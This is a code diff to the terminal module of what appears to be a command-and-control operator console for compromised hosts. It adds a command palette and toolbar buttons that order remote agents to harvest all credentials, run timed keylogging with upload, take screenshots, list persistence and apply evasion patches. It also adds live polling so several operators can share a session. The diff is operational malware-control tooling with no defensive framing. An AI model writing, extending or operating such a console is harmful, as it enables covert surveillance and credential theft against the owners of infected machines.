@@ -1,5 +1,24 @@
 window.Terminal = {
     activeSessionId: null,
+    _shownReqs: new Set(),   // request_ids already rendered (live history)
+    _histTimer: null,
+
+    // Built-in command palette for the hint row. [prefix, description].
+    COMMANDS: [
+        ['shell ', 'run an OS command (e.g. shell whoami)'],
+        ['loot:creds', 'collect all credentials into loot'],
+        ['keylog:timed ', 'keylog for N minutes (default 10), then upload to loot'],
+        ['keylog:dump', 'dump the accumulated keylog now'],
+        ['screenshot', 'capture a screenshot'],
+        ['jobs:list', 'list background jobs'],
+        ['persist:list', 'list persistence mechanisms'],
+        ['evasion:patch_all', 'apply all evasion patches'],
+        ['beacon:mode passive', 'switch to beacon (passive) mode'],
+        ['beacon:mode active', 'switch to active mode'],
+        ['shell:pty_list', 'list interactive PTYs on the host'],
+        ['config:sleep ', 'set the sleep interval (ms)'],
+        ['config:status', 'show current agent config'],
+    ],
 
     open(id, hostname) {
         this.activeSessionId = id;
@@ -9,9 +28,16 @@ window.Terminal = {
 
         const container = document.getElementById('term-output');
         container.innerHTML = '';
+        this._shownReqs = new Set();
 
         this.log('Secure connection established.', 'text-gray-500');
         this.log('Loading history...', 'text-gray-600 italic');
+
+        // Live history: poll so output from OTHER operators on this session
+        // appears without anyone refreshing the page.
+        if (this._histTimer) clearInterval(this._histTimer);
+        this._histTimer = setInterval(() => this._pollHistory(), 3000);
+        this._bindHints();
 
         setTimeout(() => {
             const input = document.getElementById('term-input');
@@ -40,13 +66,7 @@ window.Terminal = {
                 this.log('No previous history.', 'text-gray-600 italic text-xs');
             }
 
-            logs.forEach(entry => {
-                const time = new Date(entry.timestamp).toLocaleTimeString();
-                this.log(`[${time}] Output (Req #${entry.request_id}):`, 'text-blue-400 font-bold text-xs mt-2');
-                if (entry.command) this.log(`$ ${entry.command}`, 'text-gray-500 font-mono text-xs');
-                if (entry.output)  this.log(entry.output, 'text-green-300 font-mono whitespace-pre-wrap');
-                if (entry.error)   this.log(`STDERR: ${entry.error}`, 'text-red-400 font-mono whitespace-pre-wrap');
-            });
+            logs.forEach(entry => this._renderEntry(entry));
 
             container.scrollTop = container.scrollHeight;
 
@@ -57,7 +77,130 @@ window.Terminal = {
 
     close() {
         this.activeSessionId = null;
+        if (this._histTimer) { clearInterval(this._histTimer); this._histTimer = null; }
+        this._hideHints();
         document.getElementById('terminal-modal').classList.add('hidden');
+    },
+
+    // Render one history entry (used by the initial load and the live
+    // poll). Skips entries already shown.
+    _renderEntry(entry) {
+        if (entry.request_id !== undefined && entry.request_id !== null) {
+            if (this._shownReqs.has(entry.request_id)) return;
+            this._shownReqs.add(entry.request_id);
+        }
+        const time = new Date(entry.timestamp).toLocaleTimeString();
+        this.log(`[${time}] Output (Req #${entry.request_id}):`, 'text-blue-400 font-bold text-xs mt-2');
+        if (entry.command) this.log(`$ ${entry.command}`, 'text-gray-500 font-mono text-xs');
+        if (entry.output)  this.log(entry.output, 'text-green-300 font-mono whitespace-pre-wrap');
+        if (entry.error)   this.log(`STDERR: ${entry.error}`, 'text-red-400 font-mono whitespace-pre-wrap');
+    },
+
+    // Live history poll: fetch and append only entries newer than what we
+    // have already rendered.
+    async _pollHistory() {
+        const id = this.activeSessionId;
+        if (!id) return;
+        try {
+            const cleanUrl = window.Auth.url.replace(/\/$/, '');
+            const res = await fetch(`${cleanUrl}/api/hosts/${id}/history`, {
+                headers: { 'X-API-KEY': window.Auth.key }
+            });
+            if (!res.ok) return;
+            const logs = await res.json();
+            let added = false;
+            logs.forEach(entry => {
+                if (entry.request_id === undefined || this._shownReqs.has(entry.request_id)) return;
+                this._renderEntry(entry);
+                added = true;
+            });
+            if (added) {
+                const container = document.getElementById('term-output');
+                if (container) container.scrollTop = container.scrollHeight;
+            }
+        } catch (_e) { /* transient; next poll retries */ }
+    },
+
+    // ── Typing hints ─────────────────────────────────────────────────
+
+    _bindHints() {
+        const input = document.getElementById('term-input');
+        if (!input || input.dataset.hintsBound) return;
+        input.dataset.hintsBound = '1';
+        input.addEventListener('input', () => this._updateHints());
+        input.addEventListener('keydown', e => this._hintKeys(e));
+        input.addEventListener('blur', () => setTimeout(() => this._hideHints(), 150));
+    },
+
+    _hintMatches() {
+        const input = document.getElementById('term-input');
+        const v = (input?.value || '').trimStart();
+        if (!v) return [];
+        return this.COMMANDS.filter(([cmd]) => cmd.toLowerCase().startsWith(v.toLowerCase()));
+    },
+
+    _updateHints() {
+        const box = document.getElementById('term-hints');
+        if (!box) return;
+        const matches = this._hintMatches();
+        if (!matches.length) { box.style.display = 'none'; return; }
+        box.style.display = 'block';
+        box.innerHTML = matches.slice(0, 6).map(([cmd, desc]) =>
+            `<div class="term-hint-item" data-cmd="${cmd.replace(/"/g, '&quot;')}" ` +
+            `style="padding:3px 10px;cursor:pointer;font-size:12px;" ` +
+            `onmousedown="event.preventDefault();window.Terminal.applyHint('${cmd.replace(/'/g, "\\'")}')">` +
+            `<span style="color:#58a6ff;font-family:monospace;">${cmd}</span>` +
+            `<span style="color:#8b949e;margin-left:10px;">${desc}</span></div>`
+        ).join('');
+    },
+
+    applyHint(cmd) {
+        const input = document.getElementById('term-input');
+        if (!input) return;
+        input.value = cmd;
+        input.focus();
+        this._updateHints();
+    },
+
+    _hintKeys(e) {
+        if (e.key === 'Tab') {
+            const matches = this._hintMatches();
+            if (matches.length) {
+                e.preventDefault();
+                // One match: complete it. Many: complete the common prefix.
+                if (matches.length === 1) this.applyHint(matches[0][0]);
+                else {
+                    let prefix = matches[0][0];
+                    for (const [cmd] of matches) {
+                        while (!cmd.toLowerCase().startsWith(prefix.toLowerCase())) {
+                            prefix = prefix.slice(0, -1);
+                        }
+                    }
+                    const input = document.getElementById('term-input');
+                    input.value = prefix;
+                    this._updateHints();
+                }
+            }
+        } else if (e.key === 'Escape') {
+            this._hideHints();
+        }
+    },
+
+    _hideHints() {
+        const box = document.getElementById('term-hints');
+        if (box) box.style.display = 'none';
+    },
+
+    // ── Toolbar actions ──────────────────────────────────────────────
+
+    startKeylog() {
+        const minEl = document.getElementById('term-keylog-min');
+        const mins = Math.max(1, Math.min(1440, parseInt(minEl?.value, 10) || 10));
+        this.sendCommand(`keylog:timed ${mins}`);
+    },
+
+    lootCreds() {
+        this.sendCommand('loot:creds');
     },
 
     log(text, classes = '') {
